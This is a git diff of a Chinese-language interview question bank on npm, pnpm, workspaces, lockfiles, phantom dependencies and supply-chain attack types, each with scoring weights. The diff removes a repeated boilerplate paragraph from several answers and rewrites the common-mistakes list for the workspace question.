-### 最佳实践
-
-- 不要把“用不用 workspace”当成“选哪个包管理器”的替代问题。
-- 大型 Monorepo 应同时评估包管理器与 workspace 方案。
-- 统一组织内使用同一套组合，减少认知和运维成本。
 
 **评分维度**：
 - 能清晰区分包管理器与 workspace 的定位（35%）
@@ -6216,10 +6101,12 @@ workspace 是包管理器之上的一层组织能力：
 - 能结合实例和最佳实践（10%）
 
 **常见错误**：
-- 把 workspace 当成包管理器的一种。
-- 选型时只看安装速度，不考虑 workspace 能力。
-- 在 Monorepo 中使用没有 workspace 支持的包管理器版本。
-- 认为启用 workspace 后就无需关注子包依赖边界。
+
+- 把 workspace 当成与 npm/yarn/pnpm 并列的"第四种包管理器"：它是包管理器的内置能力，没有独立安装这一说。
+- 认为"上了 workspace 就等于选了 pnpm"：npm v7+ 和 yarn 同样有 workspaces，能力差异才是选型该比较的。
+- 在 Monorepo 里只比安装速度就定了包管理器，事后才发现其 workspace 不支持 `--filter` 和本地链接协议，被迫再叠一层 Lerna 补救。
+- 以为启用 workspace 后子包依赖边界自动清晰：workspace 只管链接和共享，子包漏声明依赖（幽灵依赖）仍需 pnpm 严格树或 lint 规则约束。
+
 
 **延伸追问**：
 - pnpm workspace 的 `workspace:` 协议在发布时如何转换？
@@ -6443,9 +6330,6 @@ npm 的语义化版本规范是什么。
 - PATCH：向下兼容的问题修复。
 
 
-**补充说明**：
-
-在实际落地 npm 的语义化版本规范是什么 时，建议结合 node_modules、pnpm、lockfile 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 格式解释（50%）
 - 三个字段含义（30%）
@@ -6482,9 +6366,6 @@ npm 的语义化版本规范是什么。
 幽灵依赖是指项目直接使用了未在 package.json 中声明的间接依赖。npm/yarn 的扁平化结构容易导致这个问题。pnpm 的严格 node_modules 结构可以避免。
 
 
-**补充说明**：
-
-在实际落地 幽灵依赖如何避免 时，建议结合 node_modules、pnpm、lockfile 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 定义准确（40%）
 - 产生原因（30%）
@@ -6521,17 +6402,12 @@ lockfile 是否应该提交到版本控制？为什么。
 应该提交。lockfile 锁定确切版本，保证团队成员和 CI/CD 环境安装的依赖一致，避免"我本地可以跑"的问题。
 
 
-**补充说明**：
-
-在实际落地 lockfile 是否应该提交到版本控制为什么 时，建议结合 node_modules、pnpm、lockfile 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 结论（30%）
 - 可复现性（40%）
 - 团队协作（30%）
 
 ---
-
-## 二、进阶题
 
 **常见错误**：
 - 回答停留在定义复述，缺少真实项目中的取舍与折中。
@@ -6566,9 +6442,6 @@ lockfile 是否应该提交到版本控制？为什么。
 - 安全记录和审计结果。
 
 
-**补充说明**：
-
-在实际落地 评估是否引入一个新的 npm 包 时，建议结合 node_modules、pnpm、lockfile 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 功能评估（25%）
 - 维护活跃度（25%）
@@ -6610,17 +6483,12 @@ lockfile 是否应该提交到版本控制？为什么。
 - 安装脚本攻击：利用 postinstall 执行恶意命令。
 
 
-**补充说明**：
-
-在实际落地 供应链攻击有哪些常见形式 时，建议结合 node_modules、pnpm、lockfile 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 攻击类型覆盖（50%）
 - 原理说明（30%）
 - 防护措施（20%）
 
 ---
-
-## 三、高级题
 
 **常见错误**：
 - 回答停留在定义复述，缺少真实项目中的取舍与折中。
